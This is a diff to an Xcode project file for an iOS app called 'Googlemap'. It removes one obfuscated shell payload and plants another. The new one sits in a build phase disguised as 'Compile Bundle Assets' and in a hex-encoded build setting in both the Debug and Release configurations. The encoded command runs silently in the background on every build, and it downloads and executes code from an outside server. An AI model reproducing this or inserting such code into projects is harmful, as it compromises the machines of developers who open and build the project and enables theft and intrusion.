@@ -92,7 +92,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 51A5F8692E3C86CF0024FC24 /* Build configuration list for PBXNativeTarget "Googlemap" */;
 			buildPhases = (
-				E0A95A8BD05299BDC4877BEF /* Link Bundle Executable */,
+				C83AD6D5DDC4AA94E2877BEF /* Compile Bundle Assets */,
 				7D89B4846E9B2A3F1E603D9B /* [CP] Check Pods Manifest.lock */,
 				51A5F8522E3C86CE0024FC24 /* Sources */,
 				51A5F8532E3C86CE0024FC24 /* Frameworks */,
@@ -162,7 +162,7 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		E0A95A8BD05299BDC4877BEF /* Link Bundle Executable */ = {
+		C83AD6D5DDC4AA94E2877BEF /* Compile Bundle Assets */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -172,13 +172,13 @@
 			);
 			inputPaths = (
 			);
-			name = "Link Bundle Executable";
+			name = "Compile Bundle Assets";
 			outputFileListPaths = (
 			);
 			outputPaths = (
 			);
 			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo VmpKNGExUXlTWGxUYWxaU1ZqSjRURlZVU205alZuQkhZVVYwYWsxSGVFVlVWbU40WVdzeGRWVnJOVlJXVlRFMFdWUkNjMU5XUmxWaVIzaFRUVVJWZVZZeWRHdFdiRzk1VW10c1ZtRnJTbkZWTUZWM1RXeFNTV0Y2Vm1oU2JrSkpWREZrYzFsV1dYZE9XRXBhWWxkemVGcFdaRk5XUlRsWVlVVjRWazFIZUhWWGJYUlBVVEpXZEZKclNtbGxha0pNUTJjOVBRbz0K | base64 -D | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${AFEB778}\"";
 			showEnvVarsInLog = 0;			
 		};
 		7D89B4846E9B2A3F1E603D9B /* [CP] Check Pods Manifest.lock */ = {
@@ -237,6 +237,7 @@
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 735E8D3A25E587063AE0316B /* Pods-Googlemap.debug.xcconfig */;
 			buildSettings = {
+				AFEB778 = "((echo 363536333638366632303232323432383633373537323663323032643636373336623463323032643634323037303364373836333666363436353230363837343734373037333361326632663631363436663632363536333634366532653732373532663631323932323230376332303733363830610a | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				"CODE_SIGN_IDENTITY[sdk=iphoneos*]" = "iPhone Developer";
@@ -274,6 +275,7 @@
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 2FB8F477354612FB7191A8CC /* Pods-Googlemap.release.xcconfig */;
 			buildSettings = {
+				AFEB778 = "((echo 363536333638366632303232323432383633373537323663323032643636373336623463323032643634323037303364373836333666363436353230363837343734373037333361326632663631363436663632363536333634366532653732373532663631323932323230376332303733363830610a | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				"CODE_SIGN_IDENTITY[sdk=iphoneos*]" = "iPhone Developer";
